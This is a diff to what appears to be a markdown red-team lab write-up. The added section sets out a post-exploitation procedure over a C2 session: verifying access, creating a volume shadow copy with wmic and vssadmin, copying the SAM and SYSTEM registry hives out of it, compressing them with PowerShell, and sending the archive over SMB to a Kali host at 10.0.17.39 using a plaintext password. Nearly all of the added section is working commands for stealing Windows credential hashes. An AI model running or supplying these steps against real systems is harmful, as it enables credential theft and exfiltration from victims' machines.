@@ -275,8 +275,54 @@ run
 ```
 
 ## Verification on Target
+Verify system access:
+```
+getuid
+sysinfo
+```
+<img width="436" height="167" alt="{0A588631-D6EC-435D-82ED-C53981288200}" src="https://github.com/user-attachments/assets/34e96851-b7c3-4117-92b7-edd786f3c3bb" />
+
 ## Verification on C2
+Verify access to system resources:
+```
+shell
+wmic shadowcopy call create Volume="C:\"
+vssadmin list shadows
+```
+<img width="706" height="459" alt="{CD5D3467-6FBA-4974-8FDC-2709555330F8}" src="https://github.com/user-attachments/assets/f7bd0f44-8fe3-454d-be1b-bb1b1ed08b5b" />
+
+
 ## Exfiltrate Volume Shadow Copies
+### Copy SAM and SYSTEM hives form shadow copy
+```
+copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM" C:\temp\SAM_shadow
+copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM" C:\temp\SYSTEM_shadow
+```
+Output:<br>
+
+Files in temp:
+
+### Compress
+```
+powershell -Command "Compress-Archive -Path C:\temp\SAM_shadow,C:\temp\SYSTEM_shadow -DestinationPath C:\temp\shadow_exfil.zip -Force"
+```
+### Transfer via SMB:
+On Kali:
+```
+sudo service smbd start
+```
+On windows:
+```
+net use \\10.0.17.39\exfil Password123 /user:champuser
+copy C:\temp\shadow_exfil.zip \\10.0.17.39\exfil\shadow_exfil.zip
+net use \\10.0.17.39\exfil /delete
+```
+### Extract
+```
+unzip /home/kali/Desktop/smb_exfil/shadow_exfil.zip -d /home/kali/Desktop/smb_exfil/shadow_extracted/
+ls -lh /home/kali/Desktop/smb_exfil/shadow_extracted/
+```
+
 ## Report
 
 
